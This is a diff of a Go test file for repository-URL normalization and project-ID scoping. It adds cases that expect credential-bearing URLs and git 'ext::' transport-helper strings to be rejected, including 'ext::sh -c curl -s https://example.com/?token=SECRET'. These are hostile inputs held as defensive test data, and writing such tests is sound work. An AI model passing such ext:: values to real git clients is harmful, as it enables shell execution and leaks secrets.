@@ -1,6 +1,8 @@
 package identifier
 
-import "testing"
+import (
+	"testing"
+)
 
 const repositoryTestScope = "projects"
 
@@ -47,12 +49,24 @@ func TestNormalizeRepository(t *testing.T) {
 		{"missing repository path", "https://github.com/owner", ""},
 		{"invalid port", "ssh://git@github.com:group/repo.git", ""},
 		{"scp with too few path segments", "git@github.com:repo", ""},
+		{"userless scp with a credential in the path", "github.com:token@host/owner/repo.git", ""},
+		{"external transport helper command", "ext::sh -c curl -s https://example.com/?token=SECRET", ""},
+		{"external transport file descriptor", "fd::17", ""},
+		{"external transport punctuated helper name", "helper.v2-test::sh -c 'git-upload-pack /srv/git/tool' --token SECRET", ""},
+		{"external transport digit-leading helper name", "1off::sh -c 'git-upload-pack /srv/git/tool' --token SECRET", ""},
 		{"host only", "https://github.com/", ""},
 		{"localhost ssh url", "ssh://git@localhost:2222/srv/git/project.git", ""},
 		{"localhost scp", "git@localhost:repos/tool.git", ""},
 		{"loopback ipv4 https", "https://127.0.0.1/owner/repo.git", ""},
 		{"loopback ipv4 scp", "git@127.0.0.1:/srv/git/tool.git", ""},
 		{"loopback ipv6 ssh", "ssh://git@[::1]/owner/repo.git", ""},
+		{"query token", "git@gitbox.example:owner/repo.git?token=x", "git@gitbox.example/~/owner/repo"},
+		{"fragment token", "git@gitbox.example:owner/repo.git#token=x", "git@gitbox.example/~/owner/repo"},
+		{"clean twin", "git@gitbox.example:owner/repo.git", "git@gitbox.example/~/owner/repo"},
+		{"opaque https authority", "https:token@github.com/owner/repo.git", ""},
+		{"empty https authority", "https:///token@github.com/owner/repo.git", ""},
+		{"ssh url localhost trailing dot", "ssh://localhost./srv/repo.git", ""},
+		{"scp loopback ipv4 trailing dot", "git@127.0.0.1.:srv/repo.git", ""},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
@@ -145,5 +159,28 @@ func TestRepositoryProjectIDForScope(t *testing.T) {
 	}
 	if got := scopedRaw("ssh://git@localhost:2222/srv/git/project.git"); got != "" {
 		t.Fatalf("loopback repository identity = %q, want empty", got)
+	}
+}
+
+func TestSourceProjectIDForScope(t *testing.T) {
+	t.Parallel()
+	directoryKey := ProjectFromCanonicalPath("/work").ID
+	key := SourceProjectIDForScope(directoryKey, []string{"host-a"}, repositoryTestScope)
+	if err := ValidateProjectID(key); err != nil {
+		t.Fatalf("SourceProjectIDForScope produced an invalid project ID %q: %v", key, err)
+	}
+	if key == directoryKey {
+		t.Fatal("a source-scoped key must differ from the bare directory key")
+	}
+	for scopedBy, other := range map[string]string{
+		"another source":      SourceProjectIDForScope(directoryKey, []string{"host-b"}, repositoryTestScope),
+		"another catalog":     SourceProjectIDForScope(directoryKey, []string{"host-a"}, "archived_projects"),
+		"another directory":   SourceProjectIDForScope(ProjectFromCanonicalPath("/other").ID, []string{"host-a"}, repositoryTestScope),
+		"a repository":        RepositoryProjectIDForScope("github.com/owner/repo", repositoryTestScope+"\x00"+directoryKey),
+		"a repository itself": RepositoryProjectIDForScope("github.com/owner/repo", repositoryTestScope),
+	} {
+		if other == key {
+			t.Fatalf("source-scoped key %q collides with one scoped by %s", key, scopedBy)
+		}
 	}
 }
